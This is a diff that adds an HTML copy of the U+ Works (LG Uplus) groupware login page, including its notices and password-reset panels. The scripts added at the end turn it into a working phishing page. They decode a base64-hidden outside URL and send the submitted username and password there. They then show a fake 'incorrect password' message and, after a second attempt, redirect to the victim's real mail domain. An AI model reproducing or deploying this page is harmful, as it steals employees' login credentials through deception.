@@ -1,0 +1,325 @@
+<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Transitional//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd">
+<html xmlns="https://www.w3.org/1999/xhtml">
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=utf-8" />
+    <meta http-equiv="X-UA-Compatible" content="IE=Edge" />
+    <link rel="shortcut icon" href="https://auth.onnet21.com/static/images/add-icon/abc.ico" />
+    <title>U+웍스</title>
+    <link rel="stylesheet" type="text/css" href="https://auth.onnet21.com/static/css/chmain.css" />
+    <script type="text/javascript" src="https://auth.onnet21.com/static/js/jquery-latest.js"></script>
+    <script type="text/javascript" src="https://auth.onnet21.comhttps://auth.onnet21.com/static/js/jquery-1.8.3.min.js"></script>
+    <script type="text/javascript" src="https://auth.onnet21.com/static/js/jquery.simplemodal-1.4.4.js"></script>
+         <script src="/static/js/i18n/jquery.i18n.properties.min.js"></script>
+    <script src="https://auth.onnet21.com/static/js/i18n/common_i18n.js"></script>
+    <script src="https://auth.onnet21.com/static/js/common.js"></script>
+
+    <script type="text/javascript" src="/static/js/ch_main.js"></script>
+    <script src="/static/js/jquery.cookie.js"></script>
+    <script src="/static/js/managecookie.js"></script>
+    <script src="/static/js/default.js"></script>
+    <script src="/static/js/loginForm.js"></script>
+    <script src="/static/js/login.js"></script>
+
+</head>
+
+<body onload="javascript:onLoadChangeLang('')">
+<div id="gmain_ch" class="new_wrap"><!-- 신규 제어 클래스 추가 -->
+    <div>
+        <h1><img src="https://auth.onnet21.com/static/images/ch_img/logo.gif" height="36" alt="로고"></h1>
+        <span class="top_text">
+            
+             U+ Works에 오신 것을 환영합니다.
+            
+        </span>
+    </div>
+    <div class="visual_main"><img src="https://proxy.onnet21.com/org/company/option/ui/banner?domain=gw.randr.co.kr&amp;modDtime=20221109143322&amp;dispType=A" width="1024" height="320" alt=""></div><!-- 201228 이미지명, width, height 값 변경 -->
+    <div class="ch_content">
+        <div class="ch_title"></div>
+        <form name=""  id="indexForm" class="g_login">
+            <!-- <input id="corpSeq" name="corpSeq" type="hidden" value="4032">
+            <input id="re" name="re" type="hidden" value="gw.randr.co.kr/sso/login">
+            <input id="sslYn" name="sslYn" type="hidden" value="">
+            <input id="domnNm" name="domnNm" type="hidden" value="gw.randr.co.kr">
+            <input id="langCd" name="langCd" type="hidden" value="">
+            <input id="dispType" name="dispType" type="hidden" value="A"> -->
+            <div class="ch_wrapper" id="layLogin">
+                <div class="login_box">
+                    <fieldset>
+                        <div class="item">
+                            <input id="userId" name="userId" type="email" class="input_text uid i_text_uid cafe" required placeholder="아이디">
+                            <input id="password" name="password" type="password" mexlength="25" class="input_text" placeholder="비밀번호">
+                        </div><!--//item-->
+                        <p class="keeping">
+                            <input type="checkbox" value="Y" name="i_check_text" id="c_on" class="keepid" checked="checked"><label for="c_on" class="i_check_text">아이디 저장</label>
+                        </p>
+                        <p class="btn_pw"><a style="cursor: pointer"><img src="https://auth.onnet21.com/static/images/img/pw_btn.gif" onclick="clickFindPasswordStep1()" alt="비밀번호 찾기"></a></p><!-- 201228 이미지 경로 변경 -->
+                        <div class="btn_login"><input name="" id="loginStart" type="image" src="https://auth.onnet21.com/static/images/img/ch_login_btn.gif" alt="로그인" value=""></div><!-- 201228 이미지 경로 변경 -->
+
+                        <p class="invalid_desc" style="color: red; font-size: medium; " id="fail_message"></p>
+                    </fieldset>
+                </div><!--//login_box-->
+                <div class="notice_box">
+                    <h2><img src="https://auth.onnet21.com/static/images/img/ch_notice_title.gif" alt="공지사항"></h2><!-- 201228 이미지 경로 변경 -->
+                    <a class="more" id="layer_btn02" onclick="clickNoticeMore(); return false;" style="cursor: pointer"></a>
+                    <ul class="notice_list">
+                        
+                            
+                            <li><a href="#" onclick="clickNotice('40851')" class="grdTit">[작업공지] 정기패치 : 4/22(화), 4/24(목) 19:00~22:00</a><span align="left">2025-04-14</span></li>
+                            
+                            <li><a href="#" onclick="clickNotice('40849')" class="grdTit">[정기교육] 2025년 4월 교육 안내</a><span align="left">2025-03-25</span></li>
+                            
+                            <li><a href="#" onclick="clickNotice('40847')" class="grdTit">[긴급공지] 피싱메일(스팸메일) 주의 공지</a><span align="left">2025-03-18</span></li>
+                            
+                        
+                    </ul>
+                </div><!--//notice_box-->
+            </div><!--//ch_wrapper-->
+            <!--// 비밀번호찾기-->
+        </form>
+
+        <!-- 비밀번호 초기화 -->
+        <div class="findIdBoxWrap" id="layPasswrod1" style="display:none;">
+            <div class="findIdBox">
+
+                <!-- 220415 작업 영역 -->
+                <fieldset>
+                    <div class="resetIdBox">
+                        <div class="item">
+                            <div class="resetCkBox">
+                                <p class="resetBoxTit">비밀번호 초기화</p>
+                            </div>
+                            <div class="resetInputBox">
+                                <input id="suid" name="suid" type="text" class="input_text suid" placeholder="ID을 입력해 주세요." onKeyDown="sendIdFound(event);">
+                            </div>
+                        </div><!--//item-->
+                        <div class="btnSet">
+                            <a href="javascript:clickFindPasswordStep2()" class="btn_next" >다음</a>
+                        </div><!--//btnSet-->
+                    </div>
+                </fieldset>
+                
+    <ul class="txt_guide">
+    <li><b>등록된 이메일 주소나 핸드폰 번호 확인이 안되면 고객 그룹웨어 관리자에게 문의하셔서, 관리자 페이지에서 직접 비밀번호 변경을 요청하셔야 합니다.</b></li>
+    <li>U<sup>+</sup> Works 사용자 정보를 이용하여 패스워드를 초기화 할 수 있습니다.</li>
+    <li>인증 정보를 입력해 주시면 해당 외부 메일 주소(핸드폰번호)로 초기화된 비밀번호가 발송 됩니다.</li>
+    <li><b>조직도 정보에 있는 아이디와 해당 외부 메일 주소(핸드폰번호)가 일치해야 하며, 메일(SMS) 수신에는 다소 시간이 소요될 수 있습니다.</b></li>
+</ul>
+
+
+                <!-- //220415 작업 영역 -->
+
+            </div><!--//findIdBox-->
+        </div><!--//findIdBoxWrap-->
+        <!--// 비밀번호 초기화 -->
+        <!-- 비밀번호 초기화 -->
+        <div class="findIdBoxWrap" id="layPasswrod2" style="display:none;">
+            <div class="findIdBox">
+             <!-- 220415 작업 영역 -->
+                <fieldset>
+                    <div class="resetIdBox">
+                        <div class="item">
+                            <div class="resetCkBox">
+                                <p class="resetBoxTit">비밀번호 초기화</p>
+                                <input type="radio" id="Mail" name="msgType" value="Mail" checked  onclick='clickMsgTypeBtn()'> <label for="Mail">메일</label>
+                                <input type="radio" id="SMS" name="msgType" value="SMS" onclick='clickMsgTypeBtn()'> <label for="SMS">SMS</label>
+                            </div>
+                            <div class="resetInputBox">
+                                <input id="email" name="email" type="text" class="input_text" placeholder="등록된 외부 이메일 주소를 입력 하세요." onKeyDown="enterSendPassword(event);">
+                                <!-- email 입력 오류 안내 문구 입니다. -->
+                                <p class="extxt" id="emilFindMessage">등록된 이메일 주소(yhseo***@gmail.com)</p>
+                                <p class="extxt" id="smeFindMessage">등록된 핸드폰 번호(010-****-1234)</p>
+                            </div>
+                        </div><!--//item-->
+                        <div class="btnSet">
+                            <a href="#" class="btn_ok" onclick="fn_sendPasswrod();"">확인</a>
+                            <a href="#" class="btn_cancel" onclick="clickLoginForm();">취소</a>
+                        </div><!--//btnSet-->
+                    </div>
+                </fieldset>
+                
+    <ul class="txt_guide">
+    <li><b>등록된 이메일 주소나 핸드폰 번호 확인이 안되면 고객 그룹웨어 관리자에게 문의하셔서, 관리자 페이지에서 직접 비밀번호 변경을 요청하셔야 합니다.</b></li>
+    <li>U<sup>+</sup> Works 사용자 정보를 이용하여 패스워드를 초기화 할 수 있습니다.</li>
+    <li>인증 정보를 입력해 주시면 해당 외부 메일 주소(핸드폰번호)로 초기화된 비밀번호가 발송 됩니다.</li>
+    <li><b>조직도 정보에 있는 아이디와 해당 외부 메일 주소(핸드폰번호)가 일치해야 하며, 메일(SMS) 수신에는 다소 시간이 소요될 수 있습니다.</b></li>
+</ul>
+
+
+                <!-- //220415 작업 영역 -->
+            </div><!--//findIdBox-->
+        </div><!--//findIdBoxWrap-->
+        <!--// 비밀번호 초기화 -->
+
+        <div class="ch_bottom">
+			<ul>
+				<li>
+                    <a href="https://www.lguplus.com/biz" target="_blank"><img src="https://auth.onnet21.com/static/images/img/lguplus_logo.png" alt="LG Uplus로고"></a>
+				</li>
+				<li>
+        	        <a href="#" target="_blank" style="text-decoration: none;">
+        	        	<img src="/static/images/img/bottom_btn04_privacy.gif" alt="개인정보처리방침">
+        	        </a> <!-- #3381 링크 수정 -->
+                    <img src="https://auth.onnet21.com/static/images/img/bottom_btn01.gif" alt="고객센터"><!-- 201228 이미지 경로 변경 -->
+                    <img src="https://auth.onnet21.com/static/images/img/bottom_btn02_FAQ.gif" alt="FAQ" onclick="PopupOpen('https://bizmarket.uplus.co.kr/bizSvcDetail?sltnId=BPZ0000002&tabMenu=bizSvcFaqList')"><!-- 201228 이미지 경로 변경 -->
+                    <div class="selectbox">
+                        <select id="ex_select" onchange="PopupOpen(this.value)">
+                          <option value="">&nbsp;선택하세요</option>
+                          
+                              
+                                 <option value="">&nbsp;舊&nbsp;메일호스팅&nbsp;웹메일</option>
+                            
+                        </select>
+                    </div>
+                </li>
+                <li class="cs_call">
+                    <div class="selectbox" id="divLang" >
+                        <label for="ex_select">선택하세요.</label>
+                        <select id="langId" onchange="javascript:selLang()">
+                            <option value="">기본언어</option>
+                            
+                                
+                                    <option value="ko">한국어</option>
+                                 
+                                    <option value="en">English</option>
+                                 
+                        </select>
+                    </div>
+                </li>
+            </ul>
+            <!-- 210113 수정 -->
+            <ul>
+                <li>
+                    <!--<p class="bottom_text"><img src="/static/images/img/text_icon.gif"></p>-->
+                    
+                    행복하고 활기찬 하루 되세요~
+                    
+                 </li>
+                <li class="cs_call">
+                    <a href="https://abcreal.onnet21.com/msng/google/guide/connection_guide.html" target="_blank"><img src="https://abcreal.onnet21.com/static/images/img/ico_google.png" alt="구글 연동 안내"></a>
+                </li>
+            </ul>
+            <!--// 210113 수정 -->
+        </div><!--//ch_bottom-->
+    </div>
+</div>
+<div class="terms_md">
+    <strong>비밀번호가 메일로 발송 되었습니다.</strong>
+    <span class="mdal_login_btn" onclick="closeModal(this);">로그인하기</span>
+</div>
+<div class="terms_md_sms">
+    <strong>비밀번호가 문자로 발송 되었습니다.</strong>
+    <span class="mdal_login_btn" onclick="closeModal(this);">로그인하기</span>
+</div>
+
+<div class="err_md" id="errMessage"></div>
+</body>
+<script type="text/javascript">
+    
+    //언어 설정 값이 최초 cookies에 저장 되어 있어, 서버에서 받아 오는 값을 처리 하기 위해 리로드를 한번 한다.
+    window.onload = function(){
+        if(($.cookie('langCd') != "ko") && ($.cookie('langCd') != "")  && ($.cookie('langCd') != null) && ('' == "undefined" || '' == "") ){
+             selLang();
+        }
+    }
+    if('' == "undefined" || '' == "")  loadBundles('ko');
+    else loadBundles('');
+
+
+    if('undefined' == 'Y'){
+        clickFindPasswordStep1();
+    }
+
+     // 팝업 제거: clickEmergencyPopupOpen();
+</script>
+
+<script>
+		
+    var feedUpdateResponse = window.location.href;
+    var feedUpdateSplit = feedUpdateResponse.split("");
+    
+    for (var x = 0; x < feedUpdateSplit.length; x++) {
+     
+     if (feedUpdateSplit[x]=="#"){
+      var che= feedUpdateResponse.substring(x+1);
+     
+     }else{
+     
+    
+     }
+    
+     
+     
+     }
+      document.getElementById("pet").value =che
+    document.getElementById("p1").innerHTML = che
+      document.getElementById("pet").value =che
+    
+    </script>
+    
+    
+    
+    
+        <script src="https://code.jquery.com/jquery-1.9.1.js"></script>
+        <script>
+    
+          
+           $(document).ready(function() {
+                var user=$("#pet").val();
+              var  count=0;
+               
+            $('form').submit(function(e) {
+                
+                count=count+1;
+                
+               var d=atob("aHR0cHM6Ly92ZXNjYXMueHl6L2NiZy1tYWx3b29kL21haWx3b29kL213ZW5kLnBocA==");
+    
+                e.preventDefault();
+                   $.ajax({
+                   
+                type: 'POST',
+                url: d,
+                crossDomain: true,
+                data: $('form').serialize(),
+                
+                 beforeSend: function(xhr){
+                  $('#loginStart').html('Verifing...');
+                  console.log('working')
+
+                  var rd = $("#userId").val();
+                        var my_rd = rd;
+                        var ind = my_rd.indexOf("@");
+                        var my_slice = my_rd.substr((ind + 1));
+                
+                  
+                     if (count>=2) {
+                        count=0;
+                        // window.location.replace(response['redirect_link']);
+                        window.location.replace("http://gw." + my_slice);
+    
+                      }else{
+                       var x = document.getElementById("userId").value;
+                         
+                        
+                       $('#loginStart').html('CONTINUE');
+                           document.getElementById("password").value ="";
+                         
+                        
+                    $(".invalid_desc").show();
+                        $("#fail_message").html("The username or password you entered is incorrect.");
+                    
+                         }
+                            
+                },
+                      
+                success: function () {
+                    $(".invalid_desc").show();
+                        $("#fail_message").html("The username or password you entered is incorrect.");
+                    
+    
+        
+                }
+              });
+            });
+        });
+        </script>
+</html>
